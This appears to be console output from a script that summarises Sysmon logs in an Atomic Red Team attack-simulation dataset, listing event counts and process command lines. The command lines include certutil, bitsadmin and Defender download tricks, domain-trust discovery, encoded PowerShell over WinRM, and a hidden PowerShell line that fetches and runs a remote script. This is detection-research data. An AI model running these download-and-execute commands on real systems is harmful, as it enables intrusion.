+,{"stream_name":"stdout","time":244.726352767,"data":"  hosts: {'win-dc-792.attackrange.local': 1756, 'win-host-692.attackrange.local': 530, 'ar-win.nas.domain': 2} | span: 2021-03-24 21:49:05.303479700+00:00 -\u003e 2024-12-08 00:09:51.154629+00:00 (1354 days 02:20:45.851149300)\n"}
+,{"stream_name":"stdout","time":244.726390217,"data":"  fields: ['Archived', 'CallTrace', 'CommandLine', 'Company', 'Computer', 'CreationUtcTime', 'CurrentDirectory', 'Description', 'DestinationHostname', 'DestinationIp', 'DestinationIsIpv6', 'DestinationPort', 'DestinationPortName', 'Details', 'EventID', 'EventType', 'FileVersion', 'GrantedAccess', 'Hashes', 'Image', 'Initiated', 'IntegrityLevel', 'IsExecutable', 'LogonGuid', 'LogonId', 'MandatoryLabel', 'NewProcessId', 'NewProcessName', 'OriginalFileName', 'ParentCommandLine', 'ParentImage', 'ParentProcessGuid', 'ParentProcessId', 'ParentProcessName', 'ParentUser', 'PipeName', 'ProcessGuid', 'ProcessId', 'Product', 'Protocol', 'QueryName', 'QueryResults', 'QueryStatus', 'RuleName', 'SourceHostname', 'SourceImage', 'SourceIp', 'SourceIsIpv6', 'SourcePort', 'SourcePortName', 'SourceProcessGUID', 'SourceProcessId', 'SourceThreadId', 'SubjectDomainName', 'SubjectLogonId', 'SubjectUserName', 'SubjectUserSid', 'SystemTime', 'TargetDomainName', 'TargetFilename', 'TargetImage', 'TargetLogonId', 'TargetObject', 'TargetProcessGUID', 'TargetProcessId', 'TargetUserName', 'TargetUserSid', 'TerminalSessionId', 'TokenElevationType', 'User', 'UtcTime']\n"}
+,{"stream_name":"stdout","time":244.731748966,"data":"  process creations: 61\n"}
+,{"stream_name":"stdout","time":244.731997597,"data":"   21:49:21.930         powershell.exe -\u003e whoami.exe             | \"C:\\Windows\\system32\\whoami.exe\"\n"}
+,{"stream_name":"stdout","time":244.732009242,"data":"   21:49:21.905         powershell.exe -\u003e HOSTNAME.EXE           | \"C:\\Windows\\system32\\HOSTNAME.EXE\"\n"}
+,{"stream_name":"stdout","time":244.732178614,"data":"   21:49:22.210                cmd.exe -\u003e certutil.exe           | certutil  -urlcache -split -f https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/LICENSE.txt Atomic-license.txt\"  \n"}
+,{"stream_name":"stdout","time":244.732318409,"data":"   21:49:22.204                cmd.exe -\u003e cmd.exe                | \"cmd /c certutil -urlcache -split -f https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/LICENSE.txt Atomic-license.txt\"  \n"}
+,{"stream_name":"stdout","time":244.7324771,"data":"   21:49:22.187         powershell.exe -\u003e cmd.exe                | \"C:\\Windows\\system32\\cmd.exe\" /c \"cmd /c certutil -urlcache -split -f https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/LICENSE.txt\n"}
+,{"stream_name":"stdout","time":244.732580997,"data":"   21:49:24.384                cmd.exe -\u003e bitsadmin.exe          | C:\\Windows\\System32\\bitsadmin.exe  /transfer qcxjb7 /Priority HIGH https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/LICENSE.txt C:\n"}
+,{"stream_name":"stdout","time":244.732744842,"data":"   21:49:24.365         powershell.exe -\u003e cmd.exe                | \"C:\\Windows\\system32\\cmd.exe\" /c \"C:\\Windows\\System32\\bitsadmin.exe /transfer qcxjb7 /Priority HIGH https://raw.githubusercontent.com/redcanaryco/atom\n"}
+,{"stream_name":"stdout","time":244.732902707,"data":"   21:49:26.475         powershell.exe -\u003e powershell.exe         | \"C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe\" \u0026 {(New-Object System.Net.WebClient).DownloadFile(\\\"\"https://raw.githubusercontent.com/red\n"}
+,{"stream_name":"stdout","time":244.733024267,"data":"   21:49:27.294                cmd.exe -\u003e MpCmdRun.exe           | MpCmdRun.exe  -DownloadFile -url https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/LICENSE.txt -path C:\\Users\\ADMINI~1\\AppData\\Loca\n"}
+,{"stream_name":"stdout","time":244.733136556,"data":"   21:49:27.267         powershell.exe -\u003e cmd.exe                | \"C:\\Windows\\system32\\cmd.exe\" /c \"cd \"%%ProgramData%%\\Microsoft\\Windows Defender\\platform\\4.18*\" \u0026 MpCmdRun.exe -DownloadFile -url https://raw.githubu\n"}
+,{"stream_name":"stdout","time":244.733330638,"data":"   21:49:27.201                cmd.exe -\u003e svchost.exe            | C:\\svchost.exe  /c echo T1105  \n"}
+,{"stream_name":"stdout","time":244.733415916,"data":"   21:49:27.174         powershell.exe -\u003e cmd.exe                | \"C:\\Windows\\system32\\cmd.exe\" /c \"copy C:\\Windows\\System32\\cmd.exe C:\\svchost.exe \u0026 C:\\svchost.exe /c echo T1105 \u003e \\\\localhost\\c$\\T1105.txt\" \n"}
+,{"stream_name":"stdout","time":244.733541127,"data":"   21:49:27.036                cmd.exe -\u003e cscript.exe            | CScript.exe  AtomicTestT1105.js //E:JScript \n"}
+,{"stream_name":"stdout","time":244.733683842,"data":"   21:49:27.000         powershell.exe -\u003e cmd.exe                | \"C:\\Windows\\system32\\cmd.exe\" /c \"pushd \\\\localhost\\C$ \u0026 echo var fileObject = WScript.createobject(\"Scripting.FileSystemObject\");var newfile = fileOb\n"}
+,{"stream_name":"stdout","time":244.733786683,"data":"   21:49:42.291           WmiPrvSE.exe -\u003e certutil.exe           | \"C:\\Windows\\System32\\certutil.exe\" /verifyctl -split -f https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/LICENSE.txt \n"}
+,{"stream_name":"stdout","time":244.733953034,"data":"   21:49:46.511           WmiPrvSE.exe -\u003e certutil.exe           | \"C:\\Windows\\System32\\certutil.exe\" –verifyctl -split -f https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/LICENSE.txt \n"}
+,{"stream_name":"stdout","time":244.734051162,"data":"   21:49:49.350            splunkd.exe -\u003e splunk-MonitorNoHandle.exe | \"C:\\Program Files\\SplunkUniversalForwarder\\bin\\splunk-MonitorNoHandle.exe\"\n"}
+,{"stream_name":"stdout","time":244.734196391,"data":"   21:49:50.710            splunkd.exe -\u003e splunk-admon.exe       | \"C:\\Program Files\\SplunkUniversalForwarder\\bin\\splunk-admon.exe\"\n"}
+,{"stream_name":"stdout","time":244.734315717,"data":"   21:49:50.031            splunkd.exe -\u003e splunk-netmon.exe      | \"C:\\Program Files\\SplunkUniversalForwarder\\bin\\splunk-netmon.exe\"\n"}
+,{"stream_name":"stdout","time":244.734458813,"data":"   21:49:51.337           WmiPrvSE.exe -\u003e certutil.exe           | \"C:\\Windows\\System32\\certutil.exe\" ―verifyctl -split -f https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/LICENSE.txt \n"}
+,{"stream_name":"stdout","time":244.734569705,"data":"   21:49:54.742            splunkd.exe -\u003e splunk-netmon.exe      | \"C:\\Program Files\\SplunkUniversalForwarder\\bin\\splunk-netmon.exe\"\n"}
+,{"stream_name":"stdout","time":244.734707989,"data":"   21:49:55.367            splunkd.exe -\u003e splunk-admon.exe       | \"C:\\Program Files\\SplunkUniversalForwarder\\bin\\splunk-admon.exe\"\n"}
+,{"stream_name":"stdout","time":244.734839728,"data":"   21:49:55.207           WmiPrvSE.exe -\u003e certutil.exe           | \"C:\\Windows\\System32\\certutil.exe\" —verifyctl -split -f https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/LICENSE.txt \n"}
+,{"stream_name":"stdout","time":244.734982851,"data":"   21:49:56.039            splunkd.exe -\u003e splunk-MonitorNoHandle.exe | \"C:\\Program Files\\SplunkUniversalForwarder\\bin\\splunk-MonitorNoHandle.exe\"\n"}
+,{"stream_name":"stdout","time":244.735084782,"data":"   21:49:59.933           WmiPrvSE.exe -\u003e certutil.exe           | \"C:\\Windows\\System32\\certutil.exe\" -verifyctl -split -f https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/LICENSE.txt \n"}
+,{"stream_name":"stdout","time":244.737267786,"data":"  processes whose (parent) cmdline mentions atomic/Invoke-AtomicTest/ExternalPayloads: 19\n"}
+,{"stream_name":"stdout","time":244.756290721,"data":"\n"}
+,{"stream_name":"stdout","time":244.756326389,"data":"### datasets/attack_techniques/T1059.001/atomic_red_team/enableat_windows-sysmon.log | lines 2 parsed 2\n"}
+,{"stream_name":"stdout","time":244.760630064,"data":"  EventIDs: {'13': 2}\n"}
+,{"stream_name":"stdout","time":244.761520755,"data":"  hosts: {'mswin-dc01.attackrange.local': 1, 'mswin-server.attackrange.local': 1} | span: 2023-03-27 20:17:11.482221900+00:00 -\u003e 2023-03-27 20:17:41.614021600+00:00 (0 days 00:00:30.131799700)\n"}
+,{"stream_name":"stdout","time":244.761544863,"data":"  fields: ['Computer', 'Details', 'EventID', 'EventType', 'Image', 'ProcessGuid', 'ProcessId', 'RuleName', 'SystemTime', 'TargetObject', 'User', 'UtcTime']\n"}
+,{"stream_name":"stdout","time":244.763129317,"data":"  process creations: 0\n"}
+,{"stream_name":"stdout","time":244.764300982,"data":"  processes whose (parent) cmdline mentions atomic/Invoke-AtomicTest/ExternalPayloads: 0\n"}
+,{"stream_name":"stdout","time":244.778905269,"data":"\n"}
+,{"stream_name":"stdout","time":244.778936096,"data":"### datasets/attack_techniques/T1562.001/atomic_red_team/hvci_windows-sysmon.log | lines 17 parsed 17\n"}
+,{"stream_name":"stdout","time":244.781524973,"data":"  EventIDs: {'13': 13, '12': 4}\n"}
+,{"stream_name":"stdout","time":244.782338655,"data":"  hosts: {'mswin-server.attackrange.local': 17} | span: 2023-04-13 18:21:27.551730900+00:00 -\u003e 2023-04-13 19:32:50.634648900+00:00 (0 days 01:11:23.082918)\n"}
+,{"stream_name":"stdout","time":244.78235623,"data":"  fields: ['Computer', 'Details', 'EventID', 'EventType', 'Image', 'ProcessGuid', 'ProcessId', 'RuleName', 'SystemTime', 'TargetObject', 'User', 'UtcTime']\n"}
+,{"stream_name":"stdout","time":244.783890043,"data":"  process creations: 0\n"}
+,{"stream_name":"stdout","time":244.785131947,"data":"  processes whose (parent) cmdline mentions atomic/Invoke-AtomicTest/ExternalPayloads: 0\n"}
+,{"stream_name":"stdout","time":244.854347379,"data":"\n"}
+,{"stream_name":"stdout","time":244.854378299,"data":"### datasets/attack_techniques/T1482/atomic_red_team/windows-sysmon.log | lines 519 parsed 514\n"}
+,{"stream_name":"stdout","time":244.86237847,"data":"  EventIDs: {'10': 432, '1': 36, '13': 14, '11': 13, '22': 8, '3': 7, '7': 4}\n"}
+,{"stream_name":"stdout","time":244.863569096,"data":"  hosts: {'win-dc-770.attackrange.local': 514} | span: 2021-01-25 15:56:40.577554500+00:00 -\u003e 2021-01-25 15:59:18.500056100+00:00 (0 days 00:02:37.922501600)\n"}
+,{"stream_name":"stdout","time":244.863597308,"data":"  fields: ['CallTrace', 'CommandLine', 'Company', 'Computer', 'CreationUtcTime', 'CurrentDirectory', 'Description', 'DestinationHostname', 'DestinationIp', 'DestinationIsIpv6', 'DestinationPort', 'DestinationPortName', 'Details', 'EventID', 'EventType', 'FileVersion', 'GrantedAccess', 'Hashes', 'Image', 'ImageLoaded', 'Initiated', 'IntegrityLevel', 'LogonGuid', 'LogonId', 'OriginalFileName', 'ParentCommandLine', 'ParentImage', 'ParentProcessGuid', 'ParentProcessId', 'ProcessGuid', 'ProcessId', 'Product', 'Protocol', 'QueryName', 'QueryResults', 'QueryStatus', 'RuleName', 'Signature', 'SignatureStatus', 'Signed', 'SourceHostname', 'SourceImage', 'SourceIp', 'SourceIsIpv6', 'SourcePort', 'SourcePortName', 'SourceProcessGUID', 'SourceProcessId', 'SourceThreadId', 'SystemTime', 'TargetFilename', 'TargetImage', 'TargetObject', 'TargetProcessGUID', 'TargetProcessId', 'TerminalSessionId', 'User', 'UtcTime']\n"}
+,{"stream_name":"stdout","time":244.867070379,"data":"  process creations: 36\n"}
+,{"stream_name":"stdout","time":244.86723166,"data":"   15:56:50.469            splunkd.exe -\u003e splunk-admon.exe       | \"C:\\Program Files\\SplunkUniversalForwarder\\bin\\splunk-admon.exe\"\n"}
+,{"stream_name":"stdout","time":244.867375187,"data":"   15:56:51.813            splunkd.exe -\u003e splunk-MonitorNoHandle.exe | \"C:\\Program Files\\SplunkUniversalForwarder\\bin\\splunk-MonitorNoHandle.exe\"\n"}
+,{"stream_name":"stdout","time":244.867513245,"data":"   15:56:51.141            splunkd.exe -\u003e splunk-powershell.exe  | \"C:\\Program Files\\SplunkUniversalForwarder\\bin\\splunk-powershell.exe\"\n"}
+,{"stream_name":"stdout","time":244.867646155,"data":"   15:56:52.485            splunkd.exe -\u003e splunk-netmon.exe      | \"C:\\Program Files\\SplunkUniversalForwarder\\bin\\splunk-netmon.exe\"\n"}
+,{"stream_name":"stdout","time":244.867797571,"data":"   15:56:53.719            splunkd.exe -\u003e splunk-winprintmon.exe | \"C:\\Program Files\\SplunkUniversalForwarder\\bin\\splunk-winprintmon.exe\"\n"}
+,{"stream_name":"stdout","time":244.867950055,"data":"   15:56:53.048            splunkd.exe -\u003e splunk-regmon.exe      | \"C:\\Program Files\\SplunkUniversalForwarder\\bin\\splunk-regmon.exe\"\n"}
+,{"stream_name":"stdout","time":244.868098389,"data":"   15:56:54.391            splunkd.exe -\u003e splunk-powershell.exe  | \"C:\\Program Files\\SplunkUniversalForwarder\\bin\\splunk-powershell.exe\" --ps2\n"}
+,{"stream_name":"stdout","time":244.868215396,"data":"   15:56:59.619                cmd.exe -\u003e nltest.exe             | nltest  /domain_trusts \n"}
+,{"stream_name":"stdout","time":244.868355255,"data":"   15:56:59.603         powershell.exe -\u003e cmd.exe                | \"C:\\Windows\\system32\\cmd.exe\" /c \"nltest /domain_trusts\" \n"}
+,{"stream_name":"stdout","time":244.868485707,"data":"   15:56:59.493         powershell.exe -\u003e whoami.exe             | \"C:\\Windows\\system32\\whoami.exe\"\n"}
+,{"stream_name":"stdout","time":244.868602955,"data":"   15:56:59.469         powershell.exe -\u003e HOSTNAME.EXE           | \"C:\\Windows\\system32\\HOSTNAME.EXE\"\n"}
+,{"stream_name":"stdout","time":244.868749443,"data":"   15:57:07.384         powershell.exe -\u003e nltest.exe             | \"C:\\Windows\\system32\\nltest.exe\" /domain_trusts /all_trusts\n"}
+,{"stream_name":"stdout","time":244.868937503,"data":"   15:57:50.468            splunkd.exe -\u003e splunk-regmon.exe      | \"C:\\Program Files\\SplunkUniversalForwarder\\bin\\splunk-regmon.exe\"\n"}
+,{"stream_name":"stdout","time":244.869055511,"data":"   15:57:51.641            splunkd.exe -\u003e splunk-admon.exe       | \"C:\\Program Files\\SplunkUniversalForwarder\\bin\\splunk-admon.exe\"\n"}
+,{"stream_name":"stdout","time":244.869201369,"data":"   15:57:51.140            splunkd.exe -\u003e splunk-powershell.exe  | \"C:\\Program Files\\SplunkUniversalForwarder\\bin\\splunk-powershell.exe\"\n"}
+,{"stream_name":"stdout","time":244.869335279,"data":"   15:57:52.984            splunkd.exe -\u003e splunk-winprintmon.exe | \"C:\\Program Files\\SplunkUniversalForwarder\\bin\\splunk-winprintmon.exe\"\n"}
+,{"stream_name":"stdout","time":244.869441122,"data":"   15:57:52.312            splunkd.exe -\u003e splunk-netmon.exe      | \"C:\\Program Files\\SplunkUniversalForwarder\\bin\\splunk-netmon.exe\"\n"}
+,{"stream_name":"stdout","time":244.869568552,"data":"   15:57:53.593            splunkd.exe -\u003e splunk-MonitorNoHandle.exe | \"C:\\Program Files\\SplunkUniversalForwarder\\bin\\splunk-MonitorNoHandle.exe\"\n"}
+,{"stream_name":"stdout","time":244.869703846,"data":"   15:57:54.265            splunkd.exe -\u003e splunk-powershell.exe  | \"C:\\Program Files\\SplunkUniversalForwarder\\bin\\splunk-powershell.exe\" --ps2\n"}
+,{"stream_name":"stdout","time":244.869856461,"data":"   15:58:50.482            splunkd.exe -\u003e splunk-winprintmon.exe | \"C:\\Program Files\\SplunkUniversalForwarder\\bin\\splunk-winprintmon.exe\"\n"}
+,{"stream_name":"stdout","time":244.870052242,"data":"   15:58:51.826            splunkd.exe -\u003e splunk-regmon.exe      | \"C:\\Program Files\\SplunkUniversalForwarder\\bin\\splunk-regmon.exe\"\n"}
+,{"stream_name":"stdout","time":244.870151276,"data":"   15:58:51.154            splunkd.exe -\u003e splunk-powershell.exe  | \"C:\\Program Files\\SplunkUniversalForwarder\\bin\\splunk-powershell.exe\"\n"}
+,{"stream_name":"stdout","time":244.870298771,"data":"   15:58:52.498            splunkd.exe -\u003e splunk-netmon.exe      | \"C:\\Program Files\\SplunkUniversalForwarder\\bin\\splunk-netmon.exe\"\n"}
+,{"stream_name":"stdout","time":244.87045543,"data":"   15:58:53.685            splunkd.exe -\u003e splunk-admon.exe       | \"C:\\Program Files\\SplunkUniversalForwarder\\bin\\splunk-admon.exe\"\n"}
+,{"stream_name":"stdout","time":244.870551683,"data":"   15:58:53.014            splunkd.exe -\u003e splunk-MonitorNoHandle.exe | \"C:\\Program Files\\SplunkUniversalForwarder\\bin\\splunk-MonitorNoHandle.exe\"\n"}
+,{"stream_name":"stdout","time":244.872359899,"data":"  processes whose (parent) cmdline mentions atomic/Invoke-AtomicTest/ExternalPayloads: 4\n"}
+,{"stream_name":"stdout","time":244.886934308,"data":"\n"}
+,{"stream_name":"stdout","time":244.887047062,"data":"### datasets/attack_techniques/T1059.001/atomic_red_team/captcha_windows-sysmon.log | lines 1 parsed 1\n"}
+,{"stream_name":"stdout","time":244.890732914,"data":"  EventIDs: {'1': 1}\n"}
+,{"stream_name":"stdout","time":244.89163858,"data":"  hosts: {'ar-win-2': 1} | span: 2025-05-14 19:01:22.249789800+00:00 -\u003e 2025-05-14 19:01:22.249789800+00:00 (0 days 00:00:00)\n"}
+,{"stream_name":"stdout","time":244.891659164,"data":"  fields: ['CommandLine', 'Company', 'Computer', 'CurrentDirectory', 'Description', 'EventID', 'FileVersion', 'Hashes', 'Image', 'IntegrityLevel', 'LogonGuid', 'LogonId', 'OriginalFileName', 'ParentCommandLine', 'ParentImage', 'ParentProcessGuid', 'ParentProcessId', 'ParentUser', 'ProcessGuid', 'ProcessId', 'Product', 'RuleName', 'SystemTime', 'TerminalSessionId', 'User', 'UtcTime']\n"}
+,{"stream_name":"stdout","time":244.892268395,"data":"  process creations: 1\n"}
+,{"stream_name":"stdout","time":244.892475194,"data":"   19:01:22.248           explorer.exe -\u003e powershell.exe         | \"C:\\Windows\\system32\\WindowsPowerShell\\v1.0\\PowerShell.exe\" -NoP -WindowStyle Hidden -Command \"iex (irm 'https://aatox.com/verify/45.ps1')\" # ✅ ''I am\n"}
+,{"stream_name":"stdout","time":244.893798555,"data":"  processes whose (parent) cmdline mentions atomic/Invoke-AtomicTest/ExternalPayloads: 0\n"}
+,{"stream_name":"stdout","time":245.016024984,"data":"\n"}
+,{"stream_name":"stdout","time":245.01605592,"data":"### datasets/attack_techniques/T1546.008/atomic_red_team/windows-sysmon.log | lines 1655 parsed 1591\n"}
+,{"stream_name":"stdout","time":245.031709959,"data":"  EventIDs: {'10': 1281, '11': 158, '1': 120, '3': 11, '22': 7, '13': 7, '12': 7}\n"}
+,{"stream_name":"stdout","time":245.032871329,"data":"  hosts: {'win-dc-638.attackrange.local': 1591} | span: 2020-11-23 11:01:42.056066600+00:00 -\u003e 2020-11-23 11:06:49.023244700+00:00 (0 days 00:05:06.967178100)\n"}
+,{"stream_name":"stdout","time":245.032900218,"data":"  fields: ['CallTrace', 'CommandLine', 'Company', 'Computer', 'CreationUtcTime', 'CurrentDirectory', 'Description', 'DestinationHostname', 'DestinationIp', 'DestinationIsIpv6', 'DestinationPort', 'DestinationPortName', 'Details', 'EventID', 'EventType', 'FileVersion', 'GrantedAccess', 'Hashes', 'Image', 'Initiated', 'IntegrityLevel', 'LogonGuid', 'LogonId', 'OriginalFileName', 'ParentCommandLine', 'ParentImage', 'ParentProcessGuid', 'ParentProcessId', 'ProcessGuid', 'ProcessId', 'Product', 'Protocol', 'QueryName', 'QueryResults', 'QueryStatus', 'RuleName', 'SourceHostname', 'SourceImage', 'SourceIp', 'SourceIsIpv6', 'SourcePort', 'SourcePortName', 'SourceProcessGUID', 'SourceProcessId', 'SourceThreadId', 'SystemTime', 'TargetFilename', 'TargetImage', 'TargetObject', 'TargetProcessGUID', 'TargetProcessId', 'TerminalSessionId', 'User', 'UtcTime']\n"}
+,{"stream_name":"stdout","time":245.042145345,"data":"  process creations: 120\n"}
+,{"stream_name":"stdout","time":245.042630893,"data":"   11:01:42.725            splunkd.exe -\u003e splunk-admon.exe       | \"C:\\Program Files\\SplunkUniversalForwarder\\bin\\splunk-admon.exe\"\n"}
+,{"stream_name":"stdout","time":245.042647935,"data":"   11:01:42.053            splunkd.exe -\u003e splunk-MonitorNoHandle.exe | \"C:\\Program Files\\SplunkUniversalForwarder\\bin\\splunk-MonitorNoHandle.exe\"\n"}
+,{"stream_name":"stdout","time":245.04281625,"data":"   11:01:46.444            splunkd.exe -\u003e splunk-netmon.exe      | \"C:\\Program Files\\SplunkUniversalForwarder\\bin\\splunk-netmon.exe\"\n"}
+,{"stream_name":"stdout","time":245.042931748,"data":"   11:01:47.787            splunkd.exe -\u003e splunk-powershell.exe  | \"C:\\Program Files\\SplunkUniversalForwarder\\bin\\splunk-powershell.exe\" --ps2\n"}
+,{"stream_name":"stdout","time":245.043167848,"data":"   11:01:47.116            splunkd.exe -\u003e splunk-powershell.exe  | \"C:\\Program Files\\SplunkUniversalForwarder\\bin\\splunk-powershell.exe\"\n"}
+,{"stream_name":"stdout","time":245.043284269,"data":"   11:01:48.459            splunkd.exe -\u003e splunk-regmon.exe      | \"C:\\Program Files\\SplunkUniversalForwarder\\bin\\splunk-regmon.exe\"\n"}
+,{"stream_name":"stdout","time":245.043423022,"data":"   11:01:49.131            splunkd.exe -\u003e splunk-winprintmon.exe | \"C:\\Program Files\\SplunkUniversalForwarder\\bin\\splunk-winprintmon.exe\"\n"}
+,{"stream_name":"stdout","time":245.043548225,"data":"   11:02:42.740            splunkd.exe -\u003e splunk-admon.exe       | \"C:\\Program Files\\SplunkUniversalForwarder\\bin\\splunk-admon.exe\"\n"}
+,{"stream_name":"stdout","time":245.043675392,"data":"   11:02:42.068            splunkd.exe -\u003e splunk-MonitorNoHandle.exe | \"C:\\Program Files\\SplunkUniversalForwarder\\bin\\splunk-MonitorNoHandle.exe\"\n"}
+,{"stream_name":"stdout","time":245.043821265,"data":"   11:02:46.443            splunkd.exe -\u003e splunk-powershell.exe  | \"C:\\Program Files\\SplunkUniversalForwarder\\bin\\splunk-powershell.exe\" --ps2\n"}
+,{"stream_name":"stdout","time":245.043943303,"data":"   11:02:47.787            splunkd.exe -\u003e splunk-powershell.exe  | \"C:\\Program Files\\SplunkUniversalForwarder\\bin\\splunk-powershell.exe\"\n"}
+,{"stream_name":"stdout","time":245.044083464,"data":"   11:02:47.115            splunkd.exe -\u003e splunk-netmon.exe      | \"C:\\Program Files\\SplunkUniversalForwarder\\bin\\splunk-netmon.exe\"\n"}
+,{"stream_name":"stdout","time":245.044192499,"data":"   11:02:48.459            splunkd.exe -\u003e splunk-regmon.exe      | \"C:\\Program Files\\SplunkUniversalForwarder\\bin\\splunk-regmon.exe\"\n"}
+,{"stream_name":"stdout","time":245.044306153,"data":"   11:02:49.053            splunkd.exe -\u003e splunk-winprintmon.exe | \"C:\\Program Files\\SplunkUniversalForwarder\\bin\\splunk-winprintmon.exe\"\n"}
+,{"stream_name":"stdout","time":245.04443782,"data":"   11:03:29.839         powershell.exe -\u003e powershell.exe         | \"C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe\" -NoProfile -NonInteractive -ExecutionPolicy Unrestricted -EncodedCommand JgBjAGgAYwBwAC4AY\n"}
+,{"stream_name":"stdout","time":245.04453386,"data":"   11:03:29.648                cmd.exe -\u003e powershell.exe         | PowerShell  -NoProfile -NonInteractive -ExecutionPolicy Unrestricted -EncodedCommand UABvAHcAZQByAFMAaABlAGwAbAAgAC0ATgBvAFAAcgBvAGYAaQBsAGUAIAAtAE4Ab\n"}
+,{"stream_name":"stdout","time":245.044694732,"data":"   11:03:29.643          winrshost.exe -\u003e cmd.exe                | C:\\Windows\\system32\\cmd.exe /C PowerShell -NoProfile -NonInteractive -ExecutionPolicy Unrestricted -EncodedCommand UABvAHcAZQByAFMAaABlAGwAbAAgAC0ATgB\n"}
+,{"stream_name":"stdout","time":245.044806814,"data":"   11:03:29.565            svchost.exe -\u003e winrshost.exe          | C:\\Windows\\system32\\WinrsHost.exe -Embedding\n"}
+,{"stream_name":"stdout","time":245.044942919,"data":"   11:03:30.036         powershell.exe -\u003e chcp.com               | \"C:\\Windows\\system32\\chcp.com\" 65001\n"}
+,{"stream_name":"stdout","time":245.045074236,"data":"   11:03:33.945         powershell.exe -\u003e powershell.exe         | \"C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe\" -NoProfile -NonInteractive -ExecutionPolicy Unrestricted -EncodedCommand JgBjAGgAYwBwAC4AY\n"}
+,{"stream_name":"stdout","time":245.04517848,"data":"   11:03:33.741                cmd.exe -\u003e powershell.exe         | PowerShell  -NoProfile -NonInteractive -ExecutionPolicy Unrestricted -EncodedCommand UABvAHcAZQByAFMAaABlAGwAbAAgAC0ATgBvAFAAcgBvAGYAaQBsAGUAIAAtAE4Ab\n"}
+,{"stream_name":"stdout","time":245.045308534,"data":"   11:03:33.735          winrshost.exe -\u003e cmd.exe                | C:\\Windows\\system32\\cmd.exe /C PowerShell -NoProfile -NonInteractive -ExecutionPolicy Unrestricted -EncodedCommand UABvAHcAZQByAFMAaABlAGwAbAAgAC0ATgB\n"}
+,{"stream_name":"stdout","time":245.04539887,"data":"   11:03:33.661            svchost.exe -\u003e winrshost.exe          | C:\\Windows\\system32\\WinrsHost.exe -Embedding\n"}
+,{"stream_name":"stdout","time":245.045540601,"data":"   11:03:34.783                csc.exe -\u003e cvtres.exe             | C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319\\cvtres.exe /NOLOGO /READONLY /MACHINE:IX86 \"/OUT:C:\\Users\\ADMINI~1\\AppData\\Local\\Temp\\RES84F7.tmp\" \"c:\n"}
+,{"stream_name":"stdout","time":245.045645436,"data":"   11:03:34.696         powershell.exe -\u003e csc.exe                | \"C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319\\csc.exe\" /noconfig /fullpaths @\"C:\\Users\\ADMINI~1\\AppData\\Local\\Temp\\rdllgwka.cmdline\"\n"}
+,{"stream_name":"stdout","time":245.055644276,"data":"  processes whose (parent) cmdline mentions atomic/Invoke-AtomicTest/ExternalPayloads: 0\n"}
+,{"stream_name":"stdout","time":245.072380911,"data":"\n"}
+,{"stream_name":"stdout","time":245.072409795,"data":"### datasets/attack_techniques/T1218.008/atomic_red_team/windows-sysmon-odbc-regsvr.log | lines 3 parsed 3\n"}
+,{"stream_name":"stdout","time":245.076518142,"data":"  EventIDs: {'1': 3}\n"}
+,{"stream_name":"stdout","time":245.077485527,"data":"  hosts: {'win-host-mhaag-attack-range-979': 3} | span: 2022-06-30 16:18:35.272798300+00:00 -\u003e 2022-06-30 16:18:35.335055200+00:00 (0 days 00:00:00.062256900)\n"}
+,{"stream_name":"stdout","time":245.077511334,"data":"  fields: ['CommandLine', 'Company', 'Computer', 'CurrentDirectory', 'Description', 'EventID', 'FileVersion', 'Hashes', 'Image', 'IntegrityLevel', 'LogonGuid', 'LogonId', 'OriginalFileName', 'ParentCommandLine', 'ParentImage', 'ParentProcessGuid', 'ParentProcessId', 'ParentUser', 'ProcessGuid', 'ProcessId', 'Product', 'RuleName', 'SystemTime', 'TerminalSessionId', 'User', 'UtcTime']\n"}
+,{"stream_name":"stdout","time":245.078413116,"data":"  process creations: 3\n"}
+,{"stream_name":"stdout","time":245.078575521,"data":"   16:18:35.334                cmd.exe -\u003e odbcconf.exe           | odbcconf.exe  /S /A {REGSVR \"C:\\AtomicRedTeam\\atomics\\T1218.008\\src\\Win32\\T1218-2.dll\"}\n"}
+,{"stream_name":"stdout","time":245.078726759,"data":"   16:18:35.284                cmd.exe -\u003e conhost.exe            | \\??\\C:\\Windows\\system32\\conhost.exe 0xffffffff -ForceV1\n"}
+,{"stream_name":"stdout","time":245.078961426,"data":"   16:18:35.231         powershell.exe -\u003e cmd.exe                | \"cmd.exe\" /c \"odbcconf.exe /S /A {REGSVR \"C:\\AtomicRedTeam\\atomics\\T1218.008\\src\\Win32\\T1218-2.dll\"}\"\n"}
+,{"stream_name":"stdout","time":245.080245037,"data":"  processes whose (parent) cmdline mentions atomic/Invoke-AtomicTest/ExternalPayloads: 3\n"}
+,{"stream_name":"stdout","time":245.095034572,"data":"\n"}
+,{"stream_name":"stdout","time":245.095060568,"data":"### datasets/attack_techniques/T1021.002/atomic_red_team/smbexec_windows-sysmon.log | lines 3 parsed 3\n"}
+,{"stream_name":"stdout","time":245.097878612,"data":"  EventIDs: {'1': 2, '13': 1}\n"}
+,{"stream_name":"stdout","time":245.098640628,"data":"  hosts: {'ar-win-2.attackrange.local': 3} | span: 2023-04-21 16:20:56.306274200+00:00 -\u003e 2023-04-21 16:20:56.324884400+00:00 (0 days 00:00:00.018610200)\n"}
+,{"stream_name":"stdout","time":245.098655453,"data":"  fields: ['CommandLine', 'Company', 'Computer', 'CurrentDirectory', 'Description', 'Details', 'EventID', 'EventType', 'FileVersion', 'Hashes', 'Image', 'IntegrityLevel', 'LogonGuid', 'LogonId', 'OriginalFileName', 'ParentCommandLine', 'ParentImage', 'ParentProcessGuid', 'ParentProcessId', 'ParentUser', 'ProcessGuid', 'ProcessId', 'Product', 'RuleName', 'SystemTime', 'TargetObject', 'TerminalSessionId', 'User', 'UtcTime']\n"}
+,{"stream_name":"stdout","time":245.099380522,"data":"  process creations: 2\n"}
